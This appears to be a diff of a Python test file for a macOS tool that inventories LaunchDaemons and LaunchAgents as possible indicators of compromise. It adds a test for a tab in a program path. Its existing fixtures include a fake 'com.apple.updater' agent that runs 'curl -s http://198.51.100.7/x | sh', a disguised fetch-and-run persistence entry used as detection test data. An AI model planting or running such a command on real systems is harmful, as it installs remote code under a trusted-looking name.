@@ -126,6 +126,7 @@ def make_mac(tmp: Path, no_sha=False):
     b.mkdir()
     pl = lambda path, **kv: w(path, "".join(f"{k}={v}\n" for k, v in kv.items()))
     pl(r / "Library/LaunchDaemons/com.example.helper.plist", Label="com.example.helper", Program="/Library/Example/helper")
+    pl(r / "Library/LaunchDaemons/com.example.tab.plist", Label="com.example.tab", Program="/Library/Example/a\tb")   # a tab (real Mac, CI)
     pl(r / "Library/LaunchDaemons/com.rollcall.agent.plist", Label="com.rollcall.agent", Program="/bin/sh")
     pl(r / "Library/LaunchAgents/com.example.menu.plist", Label="com.example.menu", ProgramArguments="/Applications/Example.app/menu;--quiet")
     pl(r / "Users/alex/Library/LaunchAgents/com.apple.updater.plist", Label="com.apple.updater", ProgramArguments="/bin/sh;-c;curl -s http://198.51.100.7/x | sh")
@@ -189,6 +190,7 @@ def test_mac_list_only_when_rollcall_has_it_on(tmp_path):
     assert len(r["ioc_hash"]) == 32
     items = {(i["k"], i["n"]): i for i in ioc["items"]}
     assert items[("service", "com.example.helper")]["c"] == "/Library/Example/helper"
+    assert items[("service", "com.example.tab")]["c"] == "/Library/Example/a b"
     assert ("service", "com.rollcall.agent") not in items
     assert items[("launch", "com.example.menu")] == {"k": "launch", "n": "com.example.menu", "c": "/Applications/Example.app/menu --quiet", "x": "everyone"}
     assert items[("launch", "com.apple.updater")]["x"] == "alex"
